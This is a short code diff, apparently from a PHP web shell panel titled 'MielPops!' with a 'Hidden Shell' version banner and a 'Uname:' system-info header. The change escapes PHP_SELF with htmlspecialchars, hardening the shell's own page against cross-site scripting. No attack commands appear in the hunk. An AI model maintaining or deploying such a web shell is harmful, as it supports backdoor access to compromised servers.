@@ -18,7 +18,7 @@ MielPops!
 <div class=whole>
 <form method=GET name=mf style=display:none>
 </form>
-<div id=hidden_sh><a class=alert_green target=_blank href=<?php echo ($_SERVER['PHP_SELF']); ?>?solevisible>Hidden Shell<br><small>Version: <span class=hidden_shell_version>3.0.2</span></small></a></div>
+<div id=hidden_sh><a class=alert_green target=_blank href=<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?solevisible>Hidden Shell<br><small>Version: <span class=hidden_shell_version>3.0.2</span></small></a></div>
 <div class=header><table width=100% border=0>
 <tbody><tr>
 <td width=3%><span class=header_vars>Uname:</span></td>
